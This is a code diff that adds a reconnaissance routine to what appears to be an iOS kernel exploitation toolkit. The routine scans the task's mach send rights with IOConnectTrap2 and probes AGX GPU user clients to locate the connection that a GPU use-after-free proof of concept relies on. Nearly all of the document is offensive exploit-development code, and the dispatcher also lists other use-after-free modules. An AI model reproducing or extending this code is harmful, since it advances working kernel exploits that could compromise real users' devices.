@@ -3763,6 +3763,74 @@ NSString *ModGPUUAF(void) {
     return out;
 }
 
+// ---- find the REAL GPU resource connection --------------------------------
+// The first GPU UAF run found "resource conn=0x5a03" but that is almost
+// certainly wrong: the port scan accepts the first port whose
+// trap2(p,3,1,0) is not one of three excluded codes, and on this build trap2
+// returns kr=0 for nearly everything, so it just picked an arbitrary port.
+// The proof is in the baseline - the PoC expects every ID 1..128 to answer
+// 0xe00002c2, and instead all 128 answered something else, and
+// set_resource_purgeable(1) returned kr=0.
+//
+// So this measures the actual distribution: for every send right in the task,
+// what does trap2(p,3,1,0) return?  If one port answers 0xe00002c2 and the rest
+// answer kr=0, that port is the resource connection and the PoC's oracle works
+// after all.  It also probes the AGXAcceleratorG15P_B0 user clients we can open
+// directly, at every type, which is a connection we know is real.
+NSString *ModGPUConnFind(void) {
+    NSMutableString *out = [NSMutableString string];
+    IOConnectTrap2_fn t2 = (IOConnectTrap2_fn)dlsym(RTLD_DEFAULT,
+                                                    "IOConnectTrap2");
+    if (!t2) { [out appendString @"IOConnectTrap2 not resolvable\n"]; return out; }
+
+    [out appendString @"mach send-rights in this task, trap2(p,3,1,0):\n"];
+    mach_port_name_array_t names = NULL;
+    mach_port_type_array_t types = NULL;
+    mach_msg_type_number_t ncnt = 0, tcnt = 0;
+    if (mach_port_names(mach_task_self(), &names, &ncnt, &types, &tcnt)
+        != KERN_SUCCESS) {
+        [out appendString:@"mach_port_names failed\n"]; return out;
+    }
+    NSMutableDictionary *dist = [NSMutableDictionary dictionary];
+    int sends = 0;
+    for (mach_msg_type_number_t i = 0; i < ncnt; i++) {
+        if (!(types[i] & MACH_PORT_TYPE_SEND)) continue;
+        if (names[i] < 0x100 || names[i] > 0xFFFF) continue;
+        sends++;
+        kern_return_t kr = t2((io_connect_t)names[i], 3, 1, 0);
+        NSString *k = [NSString stringWithFormat:@"%#x", kr];
+        NSNumber *n = dist[k];
+        dist[k] = @(n ? n.unsignedIntValue + 1 : 1);
+    }
+    [out appendFormat:@"  send rights in 0x100..0xFFFF: %d\n", sends];
+    for (NSString *k in dist)
+        [out appendFormat:@"    trap2 sel=3 -> %@ : %@ ports\n", k, dist[k]];
+    vm_deallocate(mach_task_self(), (vm_address_t)names,
+                  ncnt * sizeof(mach_port_name_t));
+    vm_deallocate(mach_task_self(), (vm_address_t)types,
+                  tcnt * sizeof(mach_port_type_t));
+
+    // the AGX user clients we can open ourselves
+    for (uint32_t type = 0; type < 4; type++) {
+        io_connect_t c = 0;
+        int r = openUserClient("AGXAcceleratorG15P_B0", type, &c);
+        if (r != 0) continue;
+        [out appendFormat:@"AGXAcceleratorG15P_B0 type=%u: OPEN\n", type];
+        NSMutableDictionary *d2 = [NSMutableDictionary dictionary];
+        for (uint32_t id = 1; id <= 32; id++) {
+            kern_return_t kr = t2(c, 3, id, 0);
+            NSString *k = [NSString stringWithFormat:@"%#x", kr];
+            NSNumber *n = d2[k];
+            d2[k] = @(n ? n.unsignedIntValue + 1 : 1);
+        }
+        for (NSString *k in d2)
+            [out appendFormat:@"    sel=3 id 1..32 -> %@ : %@\n", k, d2[k]];
+        IOServiceClose(c);
+    }
+    [out appendString:@"conn find done\n"];
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
@@ -3825,6 +3893,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"trap probe"])         return ModTrapProbe();
     if ([name hasPrefix:@"surface trap"])       return ModSurfaceTrap();
     if ([name hasPrefix:@"gpu uaf"])            return ModGPUUAF();
+    if ([name hasPrefix:@"gpu conn"])           return ModGPUConnFind();
     if ([name hasPrefix:@"jpeg uaf"])           return ModJPEGUAF();
     if ([name hasPrefix:@"jpeg sync"])          return ModJPEGSyncProbe();
     if ([name hasPrefix:@"jpeg stall"])         return ModJPEGStallHunt();
